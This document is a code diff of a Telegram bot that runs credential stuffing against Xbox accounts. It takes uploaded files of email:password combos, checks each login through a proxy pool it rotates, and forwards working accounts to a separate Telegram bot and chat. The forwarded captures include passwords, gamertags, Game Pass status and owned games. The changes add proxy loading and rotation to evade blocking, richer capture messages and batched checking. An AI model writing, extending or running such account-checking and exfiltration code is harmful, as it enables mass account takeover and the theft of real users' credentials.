@@ -1,8 +1,8 @@
 # bot.py
-import asyncio, io, random, time, logging, traceback, requests as _rq
+import asyncio, io, random, time, logging, traceback
 from typing import List
 
-from telegram import Update
+from telegram import Bot, Update
 from telegram.constants import ParseMode
 from telegram.error import RetryAfter, TelegramError
 from telegram.ext import (Application, ApplicationBuilder, CommandHandler,
@@ -13,6 +13,9 @@ import config
 from xbox_core import xbox_check_account, parse_combos_from_text, filter_valid_combos
 
 logging.basicConfig(format="%(asctime)s %(levelname)s %(name)s %(message)s", level=logging.INFO)
+logging.getLogger("httpx").setLevel(logging.WARNING)
+logging.getLogger("httpcore").setLevel(logging.WARNING)
+
 log = logging.getLogger("xbox-bot")
 
 file_queue: asyncio.Queue = asyncio.Queue(maxsize=config.STACK_LIMIT)
@@ -23,6 +26,35 @@ stats = {
 }
 monitor_buf: List[str] = []
 monitor_lock = asyncio.Lock()
+
+# --- PROXY STORAGE ---
+proxies: List[str] = []
+proxy_idx = 0
+proxy_lock = asyncio.Lock()
+
+async def get_next_proxy():
+    global proxy_idx
+    async with proxy_lock:
+        if not proxies: return None
+        p = proxies[proxy_idx % len(proxies)]
+        proxy_idx += 1
+        return p
+
+def load_proxies_from_text(text):
+    out = []
+    for l in text.splitlines():
+        l = l.strip()
+        if not l: continue
+        if not l.startswith(("http://", "https://", "socks4://", "socks5://")):
+            pts = l.split(":")
+            if len(pts) == 4: l = f"http://{pts[2]}:{pts[3]}@{pts[0]}:{pts[1]}"
+            elif len(pts) == 2: l = f"http://{pts[0]}:{pts[1]}"
+            else: l = f"http://{l}"
+        out.append(l)
+    return out
+
+# --- BOT 2 (FORWARDER) ---
+bot2 = Bot(token=config.FORWARD_TOKEN, request=HTTPXRequest(connection_pool_size=10))
 
 # --- TG Send Helpers ---
 
@@ -37,42 +69,52 @@ async def _send(bot_app: Application, chat_id: int, text: str) -> None:
             return
         except RetryAfter as e:
             wait = int(getattr(e, "retry_after", 5)) + 1
-            log.warning("flood wait %ss on chat %s", wait, chat_id)
             await asyncio.sleep(wait)
-        except TelegramError as e:
-            log.warning("send failed (%s) attempt %s", e, attempt + 1)
+        except TelegramError:
             await asyncio.sleep(2 * (attempt + 1))
 
-def _send_via_bot2(chat_id, text):
+def build_capture(num, email, password, data):
+    lines = [
+        f"Account number: {num}",
+        f"Email: {email}",
+        f"Password: {password}",
+        f"XUID: {data.get('xuid', 'N/A')}",
+        f"Gamertag: {data.get('gamertag', 'N/A')}",
+        f"Gamerscore: {data.get('gamerscore', '0')}",
+        f"Minecraft: {'Yes' if data.get('has_mc') else 'No'}",
+        f"Game Pass: {data.get('gp_type') or 'No'}",
+        f"Total Titles: {data.get('total_titles', 0)}"
+    ]
+    titles = data.get('titles', [])
+    if titles:
+        played = [t for t in titles if t.get('current_gs', 0) > 0]
+        others = [t for t in titles if t.get('current_gs', 0) == 0]
+        played.sort(key=lambda x: x.get('current_gs', 0), reverse=True)
+        lines.append(f"Games (played {len(played)} / total {len(titles)}):")
+        for t in played:
+            lines.append(f"  - {t.get('name')} [{t.get('current_gs', 0)}/{t.get('total_gs', 0)} GS]")
+        for t in others[:200]:
+            lines.append(f"  - {t.get('name')} [not played]")
+    return "\n".join(lines)
+
+async def forward_hit(email: str, password: str, kind: str, data: dict):
+    hit_text = build_capture(0, email, password, data)
+    
     for attempt in range(config.SEND_RETRY_MAX):
         try:
-            time.sleep(random.uniform(*config.SEND_JITTER))
-            r = _rq.post(
-                f"https://api.telegram.org/bot{config.FORWARD_TOKEN}/sendMessage",
-                json={"chat_id": chat_id, "text": text,
-                      "parse_mode": "HTML",
-                      "disable_web_page_preview": True},
-                timeout=10)
-            if r.status_code == 200: return
-            if r.status_code == 429:
-                wait = r.json().get("parameters", {}).get("retry_after", 5)
-                time.sleep(wait + 1); continue
-        except Exception:
-            time.sleep(2 * (attempt + 1))
-
-async def forward_hit(bot_app: Application, email: str, password: str, kind: str, data: dict):
-    label = {
-        "gamepass":  data.get("gp_type") or "Game Pass",
-        "minecraft": "Minecraft",
-        "gscore":    f"Gamerscore {data.get('gamerscore','0')}",
-    }.get(kind, kind)
-
-    text = (
-        f"<b>Email</b> - {email}\n"
-        f"<b>Password</b> - {password}\n"
-        f"<b>Subscription</b> - {label}"
-    )
-    await asyncio.to_thread(_send_via_bot2, config.FORWARD_CHAT, text)
+            await asyncio.sleep(random.uniform(*config.SEND_JITTER))
+            await bot2.send_message(
+                chat_id=config.FORWARD_CHAT, 
+                text=f"<pre>{hit_text}</pre>", 
+                parse_mode=ParseMode.HTML,
+                disable_web_page_preview=True,
+            )
+            return
+        except RetryAfter as e:
+            wait = int(getattr(e, "retry_after", 5)) + 1
+            await asyncio.sleep(wait)
+        except TelegramError:
+            await asyncio.sleep(2 * (attempt + 1))
 
 async def push_monitor(line: str, bot_app: Application):
     async with monitor_lock:
@@ -102,9 +144,10 @@ async def worker(bot_app: Application, worker_id: int):
 
             async def check_one(email, password):
                 nonlocal hits_this_file
+                proxy = await get_next_proxy()
                 async with sem:
                     res = await loop.run_in_executor(
-                        None, xbox_check_account, email, password, None
+                        None, xbox_check_account, email, password, proxy
                     )
                 kind = res.get("status")
                 async with stats_lock:
@@ -118,12 +161,16 @@ async def worker(bot_app: Application, worker_id: int):
                 await push_monitor(f"[C{worker_id}] {short:>4} {email}:{password}", bot_app)
 
                 if kind in config.FORWARD_KINDS and res.get("data"):
-                    await forward_hit(bot_app, email, password, kind, res["data"])
+                    await forward_hit(email, password, kind, res["data"])
                     hits_this_file += 1
                     async with stats_lock:
                         stats["hits"] += 1
 
-            await asyncio.gather(*(check_one(e, p) for e, p in combos))
+            # CHUNK THE COMBOS TO PREVENT MEMORY SPIKE
+            chunk_size = 100
+            for i in range(0, len(combos), chunk_size):
+                chunk = combos[i:i+chunk_size]
+                await asyncio.gather(*(check_one(e, p) for e, p in chunk))
 
             async with stats_lock:
                 stats["files_checked"] += 1
@@ -153,7 +200,7 @@ async def monitor_flusher(bot_app: Application):
 async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if update.effective_user.id != config.OWNER_ID: return
     await update.message.reply_text(
-        "Xbox checker online.\nSend a <code>.txt</code> file."
+        "Xbox checker online.\nSend a <code>.txt</code> file of combos.\nSend a <code>.txt</code> file of proxies to load them."
     )
 
 async def cmd_queue(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -165,7 +212,8 @@ async def cmd_queue(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             f"Combos: {stats['combos_checked']}\n"
             f"Hits: {stats['hits']}\n"
             f"Rejected: {stats['files_rejected']}\n"
-            f"Workers: {config.WORKERS}"
+            f"Workers: {config.WORKERS}\n"
+            f"Proxies loaded: {len(proxies)}"
         )
 
 async def on_document(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -175,15 +223,25 @@ async def on_document(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         await update.message.reply_text("Only .txt files.")
         return
 
-    if file_queue.full():
-        await update.message.reply_text(f"Stack full ({config.STACK_LIMIT}). Try again shortly.")
-        return
-
     file = await doc.get_file()
     buf = io.BytesIO()
     await file.download_to_memory(buf)
     text = buf.getvalue().decode("utf-8", errors="ignore")
     
+    if "proxy" in doc.file_name.lower():
+        global proxies
+        new_proxies = load_proxies_from_text(text)
+        if new_proxies:
+            proxies = new_proxies
+            await update.message.reply_text(f"Loaded {len(proxies)} proxies.")
+        else:
+            await update.message.reply_text("No valid proxies found in file.")
+        return
+
+    if file_queue.full():
+        await update.message.reply_text(f"Stack full ({config.STACK_LIMIT}). Try again shortly.")
+        return
+
     raw_combos = parse_combos_from_text(text)
     if not raw_combos:
         await update.message.reply_text(f"{doc.file_name}: no combos found.")
@@ -207,7 +265,7 @@ async def on_document(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
 async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if update.effective_user.id != config.OWNER_ID: return
-    await update.message.reply_text("Send a .txt file.")
+    await update.message.reply_text("Send a .txt file. (Name it 'proxy.txt' to load proxies)")
 
 # --- Startup ---
 
